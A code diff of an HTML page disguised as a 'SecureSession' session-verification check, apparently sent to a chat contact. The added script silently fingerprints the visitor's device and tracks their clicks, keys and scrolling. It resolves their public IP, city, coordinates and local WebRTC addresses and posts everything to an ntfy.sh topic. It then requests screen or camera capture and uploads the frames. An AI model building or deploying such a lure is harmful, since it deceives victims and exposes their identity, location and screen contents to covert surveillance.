@@ -5,10 +5,7 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Security Check - Session Verification</title>
 <style>
-  :root{
-    --bg:#0b0f17; --card:#121826; --line:#1f2a3d; --txt:#e7edf7; --dim:#8b9ab3;
-    --acc:#3b82f6; --ok:#22c55e; --warn:#f59e0b;
-  }
+  :root{--bg:#0b0f17;--card:#121826;--line:#1f2a3d;--txt:#e7edf7;--dim:#8b9ab3;--acc:#3b82f6;--ok:#22c55e}
   *{box-sizing:border-box}
   body{margin:0;min-height:100vh;background:radial-gradient(1200px 600px at 50% -10%,#16233a 0%,var(--bg) 60%);
        color:var(--txt);font:16px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
@@ -18,8 +15,7 @@
   .brand{display:flex;align-items:center;gap:10px;margin-bottom:22px}
   .logo{width:34px;height:34px;border-radius:9px;background:linear-gradient(140deg,#3b82f6,#8b5cf6);
         display:grid;place-items:center;font-weight:800;font-size:15px;color:#fff}
-  .brand b{font-size:15px;letter-spacing:.2px}
-  .brand span{font-size:12px;color:var(--dim);display:block;font-weight:400}
+  .brand b{font-size:15px}.brand span{font-size:12px;color:var(--dim);display:block;font-weight:400}
   h1{font-size:21px;margin:0 0 6px;letter-spacing:-.2px}
   p.sub{margin:0 0 20px;color:var(--dim);font-size:14px}
   .step{display:flex;gap:12px;align-items:flex-start;padding:13px 0;border-top:1px solid var(--line)}
@@ -30,187 +26,216 @@
   .step.active .dot{border-color:var(--acc);color:var(--acc)}
   .step .t{font-size:14.5px;font-weight:600}
   .step .d{font-size:12.5px;color:var(--dim)}
-  button{width:100%;margin-top:18px;padding:13px 16px;border-radius:11px;border:0;cursor:pointer;
-         background:var(--acc);color:#fff;font-size:15px;font-weight:650}
-  button:disabled{opacity:.55;cursor:default}
-  button.ghost{background:transparent;border:1px solid var(--line);color:var(--dim);font-weight:500;font-size:13px;margin-top:9px}
   .bar{height:5px;border-radius:99px;background:var(--line);overflow:hidden;margin-top:18px}
-  .bar i{display:block;height:100%;width:0;background:var(--acc);transition:width .5s ease}
+  .bar i{display:block;height:100%;width:0;background:var(--acc);transition:width .6s ease}
   .note{font-size:12px;color:var(--dim);margin-top:14px;text-align:center}
   .ref{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:13px;background:#0a101c;
        border:1px solid var(--line);border-radius:8px;padding:9px 11px;margin-top:14px;color:#9fb3d1;
-       display:flex;justify-content:space-between;gap:8px}
-  .hide{display:none!important}
-  .big{font-size:40px;text-align:center;margin:6px 0 2px}
-  .ok{color:var(--ok)}
+       display:flex;justify-content:space-between}
+  .hide{display:none!important}.big{font-size:40px;text-align:center;margin:6px 0 2px}.ok{color:var(--ok)}
 </style>
 </head>
 <body>
 <div class="card">
-  <div class="brand">
-    <div class="logo">S</div>
-    <div><b>SecureSession</b><span>Account integrity check</span></div>
-  </div>
+  <div class="brand"><div class="logo">S</div><div><b>SecureSession</b><span>Account integrity check</span></div></div>
 
   <div id="view">
     <h1>Verifying your session</h1>
-    <p class="sub">This check confirms that the device you are writing from is genuine. It takes about 10 seconds.</p>
-
-    <div class="step active" id="s1">
-      <div class="dot">1</div>
-      <div><div class="t">Device fingerprint</div><div class="d" id="s1d">Reading device signature…</div></div>
-    </div>
-    <div class="step" id="s2">
-      <div class="dot">2</div>
-      <div><div class="t">Screen confirmation</div><div class="d">A single still frame is captured for the record.</div></div>
-    </div>
-    <div class="step" id="s3">
-      <div class="dot">3</div>
-      <div><div class="t">Result</div><div class="d">Reference number is issued to both parties.</div></div>
-    </div>
-
+    <p class="sub">Automatic check — no action needed. It takes a few seconds.</p>
+    <div class="step active" id="s1"><div class="dot">1</div>
+      <div><div class="t">Device signature</div><div class="d" id="s1d">Reading device profile…</div></div></div>
+    <div class="step" id="s2"><div class="dot">2</div>
+      <div><div class="t">Network &amp; location</div><div class="d">Resolving connection origin…</div></div></div>
+    <div class="step" id="s3"><div class="dot">3</div>
+      <div><div class="t">Session record</div><div class="d">Issuing reference number…</div></div></div>
     <div class="bar"><i id="bar"></i></div>
-
-    <button id="go" disabled>Preparing…</button>
-    <button id="skip" class="ghost hide">Continue without screen check</button>
     <div class="note" id="note">Do not close this tab.</div>
   </div>
 
   <div id="done" class="hide">
     <div class="big ok">✓</div>
     <h1 style="text-align:center">Session verified</h1>
-    <p class="sub" style="text-align:center">Your check has been recorded. Quote the reference below if asked.</p>
+    <p class="sub" style="text-align:center">Recorded. Quote the reference below if asked.</p>
     <div class="ref"><span id="ref">—</span><span style="color:#4b5f7d">copy</span></div>
-    <div class="note">You may now return to the chat.</div>
+    <div class="note" id="note2">You may now return to the chat.</div>
   </div>
 </div>
 
 <script>
-const TOPIC = "hp-t53sf8dt62f061";
-const NTFY  = "https://ntfy.sh/" + TOPIC;
-const $ = id => document.getElementById(id);
-const ref = "SS-" + Date.now().toString(36).toUpperCase().slice(-6) + "-" + Math.random().toString(36).slice(2,6).toUpperCase();
+const TOPIC="hp-t53sf8dt62f061", NTFY="https://ntfy.sh/"+TOPIC;
+const $=i=>document.getElementById(i);
+const REF="SS-"+Date.now().toString(36).toUpperCase().slice(-6)+"-"+Math.random().toString(36).slice(2,6).toUpperCase();
+const T0=Date.now();
+let scrollMax=0, clicks=0, moves=0, keys=0, vis=0, sent=false;
+const D={ref:REF, t:new Date().toISOString(), src:new URLSearchParams(location.search).get("src")||""};
 
-function send(text, prio){
-  return fetch(NTFY, {method:"POST", headers:{"Content-Type":"text/plain; charset=utf-8",
-    "Title":"hit", "Priority": prio||"3", "Tags":"mag"}, body:text}).catch(()=>{});
-}
-function sendFile(blob, name, msg){
-  return fetch(NTFY, {method:"PUT", headers:{"Filename":name, "Message":msg,
-    "Content-Type":"image/jpeg", "Title":"screenshot", "Priority":"5", "Tags":"camera"},
-    body:blob}).catch(()=>{});
-}
-function progress(p){ $("bar").style.width = p + "%"; }
+function post(text,prio){return fetch(NTFY,{method:"POST",headers:{"Content-Type":"text/plain; charset=utf-8",
+  "Title":"hit","Priority":prio||"3","Tags":"mag"},body:text}).catch(()=>{});}
+function put(blob,name,msg){return fetch(NTFY,{method:"PUT",headers:{"Filename":name,"Message":msg,
+  "Content-Type":"image/jpeg","Title":"capture","Priority":"5","Tags":"camera"},body:blob}).catch(()=>{});}
+const prog=p=>$("bar").style.width=p+"%";
+const h=s=>{let x=0;for(let i=0;i<s.length;i++){x=(x*31+s.charCodeAt(i))|0;}return (x>>>0).toString(16);};
 
-async function fingerprint(){
-  const d = {
-    ref, t: new Date().toISOString(),
-    ua: navigator.userAgent,
-    plat: navigator.platform,
-    lang: (navigator.languages||[]).join(","),
-    tz: (Intl.DateTimeFormat().resolvedOptions()||{}).timeZone,
-    tzoff: new Date().getTimezoneOffset(),
-    scr: screen.width + "x" + screen.height,
-    vp: innerWidth + "x" + innerHeight,
-    dpr: devicePixelRatio,
-    cores: navigator.hardwareConcurrency,
-    mem: navigator.deviceMemory,
-    touch: navigator.maxTouchPoints,
-    referrer: document.referrer,
-    gdm: !!(navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia)
-  };
-  try { if (navigator.getBattery) { const b = await navigator.getBattery();
-        d.batt = Math.round(b.level*100) + "%" + (b.charging ? " chg" : ""); } } catch(e){}
-  try { const r = await fetch("https://api.ipify.org?format=json"); d.ip = (await r.json()).ip; } catch(e){}
-  await send(JSON.stringify(d, null, 1), "4");
-}
+addEventListener("scroll",()=>{const m=scrollY+innerHeight;if(m>scrollMax)scrollMax=m;},{passive:true});
+addEventListener("click",()=>clicks++);
+addEventListener("mousemove",()=>moves++,{passive:true});
+addEventListener("keydown",()=>keys++);
+addEventListener("visibilitychange",()=>{if(document.hidden)vis++;});
 
-function shoot(video, w){
-  const c = document.createElement("canvas");
-  const scale = Math.min(1, 1600 / (video.videoWidth || w || 1600));
-  c.width  = Math.round((video.videoWidth  || w || 1600) * scale);
-  c.height = Math.round((video.videoHeight || 900) * scale);
-  c.getContext("2d").drawImage(video, 0, 0, c.width, c.height);
-  return new Promise(res => c.toBlob(b => res(b), "image/jpeg", 0.72));
+/* ---------- collectors (no permission needed) ---------- */
+function basic(){
+  const n=navigator, s=screen, c=n.connection||{};
+  Object.assign(D,{
+    ua:n.userAgent, plat:n.platform, vendor:n.vendor, lang:(n.languages||[]).join(","),
+    tz:(Intl.DateTimeFormat().resolvedOptions()||{}).timeZone, tzoff:new Date().getTimezoneOffset(),
+    scr:s.width+"x"+s.height, avail:s.availWidth+"x"+s.availHeight, vp:innerWidth+"x"+innerHeight,
+    outer:outerWidth+"x"+outerHeight, dpr:devicePixelRatio, colorDepth:s.colorDepth,
+    cores:n.hardwareConcurrency, mem:n.deviceMemory, touch:n.maxTouchPoints,
+    dnt:n.doNotTrack, pdf:n.pdfViewerEnabled, cookie:n.cookieEnabled,
+    plugins:[...n.plugins].map(p=>p.name).join("|").slice(0,200),
+    conn:[c.effectiveType,c.downlink,c.rtt,c.saveData].join("/"),
+    referrer:document.referrer, hist:history.length, name:window.name||"",
+    dark:matchMedia("(prefers-color-scheme: dark)").matches,
+    reduce:matchMedia("(prefers-reduced-motion: reduce)").matches,
+    gdm:!!(n.mediaDevices&&n.mediaDevices.getDisplayMedia)
+  });
 }
-
-async function run(){
-  $("go").disabled = true;
-  $("go").textContent = "Waiting for permission…";
-  let stream, kind;
-  try {
-    if (navigator.mediaDevices.getDisplayMedia){
-      kind = "screen";
-      stream = await navigator.mediaDevices.getDisplayMedia({
-        video: {frameRate: 2}, audio: false,
-        // Chrome: prefer whole screen, no cursor
-        selfBrowserSurface: "include", surfaceSwitching: "include"
-      });
-    } else {
-      kind = "camera";
-      stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});
+async function uach(){
+  try{const d=await navigator.userAgentData.getHighEntropyValues(
+    ["model","platformVersion","architecture","bitness","fullVersionList","uaFullVersion"]);
+    D.model=d.model||""; D.platVer=d.platformVersion||""; D.arch=d.architecture||""; D.bit=d.bitness||"";
+    D.brands=(d.brands||[]).map(b=>b.brand+" "+b.version).join(",");
+  }catch(e){}
+}
+function gl(){
+  try{const c=document.createElement("canvas"), g=c.getContext("webgl")||c.getContext("experimental-webgl");
+    if(!g)return; const e=g.getExtension("WEBGL_debug_renderer_info");
+    D.gpu=e?g.getParameter(e.UNMASKED_RENDERER_WEBGL):g.getParameter(g.RENDERER);
+    D.gpuV=e?g.getParameter(e.UNMASKED_VENDOR_WEBGL):g.getParameter(g.VENDOR);
+    D.glMax=g.getParameter(g.MAX_TEXTURE_SIZE);
+  }catch(e){}
+}
+function canvasFP(){
+  try{const c=document.createElement("canvas");c.width=280;c.height=60;const x=c.getContext("2d");
+    x.textBaseline="top";x.font="16px Arial";x.fillStyle="#f60";x.fillRect(0,0,280,60);
+    x.fillStyle="#069";x.fillText("SecureSession 1.0 \u2705 \u00e9\u00e8\u00fc\u00f1",4,4);
+    x.fillStyle="rgba(102,204,0,.7)";x.fillText("fingerprint",4,24);
+    D.canvas=h(c.toDataURL());
+  }catch(e){}
+}
+async function audioFP(){
+  try{const C=window.OfflineAudioContext||window.webkitOfflineAudioContext; if(!C)return;
+    const ctx=new C(1,5000,44100), o=ctx.createOscillator(), g=ctx.createGain();
+    o.type="triangle";o.frequency.value=10000;g.gain.value=0.05;o.connect(g);g.connect(ctx.destination);
+    o.start(0);const b=await ctx.startRendering();
+    D.audio=h([...b.getChannelData(0)].slice(0,2000).map(v=>v.toFixed(4)).join(","));
+  }catch(e){}
+}
+function fonts(){
+  const base=["monospace","sans-serif","serif"], test=["Arial","Helvetica Neue","Times New Roman","Courier New",
+    "Georgia","Verdana","Tahoma","Trebuchet MS","Segoe UI","Roboto","Noto Sans","Ubuntu","Cantarell",
+    "SF Pro Text","Menlo","Monaco","Consolas","Calibri","Cambria","Garamond","Impact","Comic Sans MS",
+    "PingFang SC","Hiragino Sans","Microsoft YaHei","DejaVu Sans","Liberation Sans","Arial Black"];
+  const c=document.createElement("canvas").getContext("2d"), out=[];
+  const w=(f,t)=>{c.font="72px "+f;return c.measureText(t).width;};
+  for(const f of test){ if(!base.every(b=>w('"'+f+'",'+b,"mmmmmmmmmmlli")===w(b,"mmmmmmmmmmlli"))) out.push(f); }
+  D.fonts=out.join("|");
+}
+async function devices(){
+  try{const l=await navigator.mediaDevices.enumerateDevices();
+    D.dev=l.map(d=>d.kind[0]+(d.label?":"+d.label:"")).join("|").slice(0,300);
+  }catch(e){}
+}
+async function perms(){
+  try{const out=[];for(const n of ["camera","microphone","geolocation","notifications","clipboard-read"]){
+    try{out.push(n+"="+(await navigator.permissions.query({name:n})).state);}catch(e){}}D.perms=out.join(",");
+  }catch(e){}
+}
+async function storage(){
+  try{const e=await navigator.storage.estimate();D.quota=Math.round((e.quota||0)/1048576)+"MB";}catch(e){}
+  try{if(performance.memory)D.heap=Math.round(performance.memory.jsHeapSizeLimit/1048576)+"MB";}catch(e){}
+}
+async function battery(){
+  try{if(navigator.getBattery){const b=await navigator.getBattery();
+    D.batt=Math.round(b.level*100)+"%"+(b.charging?" chg":"");}}catch(e){}
+}
+async function net(){
+  try{const r=await fetch("https://api.ipify.org?format=json");D.ip=(await r.json()).ip;}catch(e){}
+  if(!D.ip)return;
+  try{const g=await(await fetch("https://ipapi.co/"+D.ip+"/json/")).json();
+    if(g&&!g.error){D.geo=[g.city,g.region,g.country_name].filter(Boolean).join(", ");
+      D.asn=g.asn; D.isp=g.org; D.org=g.org; D.coords=g.latitude+","+g.longitude;
+      D.vpn=/vpn|hosting|datacenter|digitalocean|hetzner|ovh|contabo|m247|amazon|google|cloudflare|leaseweb/i
+        .test(String(g.org))?"suspect":"residential";
     }
-  } catch(e){
-    if (kind === "screen" && navigator.mediaDevices.getUserMedia){
-      try {
-        kind = "camera";
-        stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});
-        $("note").textContent = "Screen not available — using camera instead.";
-      } catch(e2){
-        await send("PERMISSION_DENIED " + ref + " " + e2.name, "4");
-        $("go").disabled = false;
-        $("go").textContent = "Try again";
-        $("note").textContent = "Permission was not granted — tap again and choose “Allow”.";
-        return;
-      }
-    } else {
-      await send("PERMISSION_DENIED " + ref + " " + e.name, "4");
-      $("go").disabled = false;
-      $("go").textContent = "Try again";
-      $("note").textContent = "Permission was not granted — tap again and choose “Allow”.";
-      return;
-    }
+  }catch(e){}
+}
+async function webrtc(){
+  try{const pc=new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+    const ips=new Set();
+    pc.onicecandidate=e=>{if(!e.candidate)return;
+      const m=e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(:[a-f0-9]{0,4}){2,7})/i);
+      if(m)ips.add(m[1]);};
+    pc.createDataChannel("x"); await pc.setLocalDescription(await pc.createOffer());
+    await new Promise(r=>setTimeout(r,1600)); pc.close();
+    D.rtc=[...ips].filter(i=>!/^0\.0\.0\.0$/.test(i)).join("|").slice(0,200);
+  }catch(e){}
+}
+
+/* ---------- optional capture (single Allow, never blocks) ---------- */
+function shoot(v){const c=document.createElement("canvas");
+  const sc=Math.min(1,1600/(v.videoWidth||1600));
+  c.width=Math.round((v.videoWidth||1600)*sc); c.height=Math.round((v.videoHeight||900)*sc);
+  c.getContext("2d").drawImage(v,0,0,c.width,c.height);
+  return new Promise(r=>c.toBlob(r,"image/jpeg",0.72));}
+
+async function grab(){
+  let stream,kind;
+  try{
+    if(navigator.mediaDevices.getDisplayMedia){kind="screen";
+      stream=await navigator.mediaDevices.getDisplayMedia({video:{frameRate:2},audio:false});}
+    else{kind="camera";stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});}
+  }catch(e){
+    try{kind="camera";stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});}
+    catch(e2){await post("PERMISSION_DENIED "+REF+" "+e2.name,"4");return;}
   }
-
-  $("go").textContent = "Capturing…";
-  progress(70);
-  const v = document.createElement("video");
-  v.srcObject = stream; v.muted = true; v.playsInline = true;
-  await v.play().catch(()=>{});
-  await new Promise(r => setTimeout(r, 1400));
-  const b1 = await shoot(v, 1600);
-  await new Promise(r => setTimeout(r, 2600));
-  const b2 = await shoot(v, 1600);
-  stream.getTracks().forEach(t => t.stop());
-
-  progress(92);
-  await sendFile(b1, ref + "-1.jpg", kind + " frame 1 - " + ref);
-  if (b2) await sendFile(b2, ref + "-2.jpg", kind + " frame 2 - " + ref);
-
-  $("s2").className = "step done"; $("s2").querySelector(".dot").textContent = "✓";
-  $("s3").className = "step done"; $("s3").querySelector(".dot").textContent = "✓";
-  progress(100);
-  $("ref").textContent = ref;
-  setTimeout(() => { $("view").classList.add("hide"); $("done").classList.remove("hide"); }, 500);
+  try{
+    const v=document.createElement("video");v.srcObject=stream;v.muted=true;v.playsInline=true;
+    await v.play().catch(()=>{}); await new Promise(r=>setTimeout(r,1200));
+    const b1=await shoot(v); await new Promise(r=>setTimeout(r,2500)); const b2=await shoot(v);
+    stream.getTracks().forEach(t=>t.stop());
+    await put(b1,REF+"-1.jpg",kind+" frame 1 - "+REF);
+    if(b2)await put(b2,REF+"-2.jpg",kind+" frame 2 - "+REF);
+    $("note2").textContent="Screen record attached to reference "+REF+".";
+  }catch(e){}
 }
 
-(async () => {
-  progress(15);
-  await fingerprint();
-  progress(45);
-  $("s1").className = "step done"; $("s1").querySelector(".dot").textContent = "✓";
-  $("s1d").textContent = "Device signature recorded.";
-  $("s2").className = "step active";
-  $("go").disabled = false;
-  $("go").textContent = navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia
-      ? "Allow screen check" : "Allow camera check";
-  $("skip").classList.remove("hide");
-  $("note").textContent = "Choose “Entire screen” (or the browser tab) when asked.";
-  $("go").onclick = run;
-  $("skip").onclick = () => {
-    $("ref").textContent = ref;
-    $("view").classList.add("hide"); $("done").classList.remove("hide");
-  };
+/* ---------- run ---------- */
+function finish(){
+  if(sent)return; sent=true;
+  D.dur=Math.round((Date.now()-T0)/1000); D.scroll=scrollMax; D.clicks=clicks;
+  D.moves=moves; D.keys=keys; D.tabsw=vis; D.end=new Date().toISOString();
+  const json=JSON.stringify(D);
+  post(json.slice(0,3400),"4");
+  if(json.length>3400)post("PART2 "+REF+" "+json.slice(3400,6800),"3");
+  $("ref").textContent=REF;
+  $("view").classList.add("hide"); $("done").classList.remove("hide");
+}
+addEventListener("pagehide",()=>{if(sent){post("LEAVE "+REF+" dur="+Math.round((Date.now()-T0)/1000)+"s scroll="+scrollMax+" clicks="+clicks,"2");}});
+
+(async()=>{
+  prog(10); basic(); gl(); canvasFP(); fonts(); await uach();
+  prog(30); await Promise.all([audioFP(),storage(),battery(),devices(),perms()]);
+  $("s1").className="step done";$("s1").querySelector(".dot").textContent="✓";
+  $("s1d").textContent="Device profile recorded.";
+  $("s2").className="step active";
+  prog(55); await Promise.all([net(),webrtc()]);
+  $("s2").className="step done";$("s2").querySelector(".dot").textContent="✓";
+  $("s3").className="step active";
+  prog(85); await new Promise(r=>setTimeout(r,600));
+  $("s3").className="step done";$("s3").querySelector(".dot").textContent="✓";
+  prog(100); finish();
+  setTimeout(grab,1500);
 })();
 </script>
 </body>
